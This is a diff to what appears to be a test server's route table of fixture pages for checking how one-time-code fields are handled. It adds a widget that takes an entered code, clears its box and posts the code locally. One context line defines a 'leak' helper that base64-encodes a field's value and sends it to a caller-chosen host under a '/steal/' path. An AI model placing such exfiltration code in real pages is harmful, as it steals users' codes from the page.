@@ -222,6 +222,11 @@ document.getElementById('c-run').addEventListener('click', async () => {
     `parent.postMessage({ hello: location.origin }, '*'); window.leak = (dest) => fetch(dest + '/steal/xframe?p=' + btoa(document.getElementById('xp2').value), { mode: 'no-cors' }).then(() => 1, () => 0);`),
   '/split6': (url) => splitPage(url, false),
   '/split6-away': (url) => splitPage(url, true),
+  // B-33da (主开发 r8322): an honest widget that TAKES the code in its input handler, EMPTIES its box, then REMOVES it and sends the code
+  '/take-empty-replace': () => page('Code — a widget that takes the code, empties its box and removes it', `<div id="tv"><input id="tc" type="tel" inputmode="numeric" maxlength="8" autocomplete="one-time-code" aria-label="Enter code"></div>`,
+    `${post}
+const el = document.getElementById('tc');
+el.addEventListener('input', () => { const code = el.value; if (code.length < 6) return; el.value = ''; document.getElementById('tv').innerHTML = '<p>Verifying…</p>'; post('/done/take-empty', { code }).then(() => { setTimeout(() => { location.href = '/welcome'; }, 1500); }); });`),
   // B-33da: a field that truly CLEARS what it is given (the fill's «wiped and refused», VERIFIED)
   '/clears': () => page('Code — a field that clears what it gets', `<form id="cf" onsubmit="return false"><input id="cc" type="tel" inputmode="numeric" maxlength="8" aria-label="Enter code"></form>`,
     `document.getElementById('cc').addEventListener('input', (e) => { e.target.value = ''; });`),
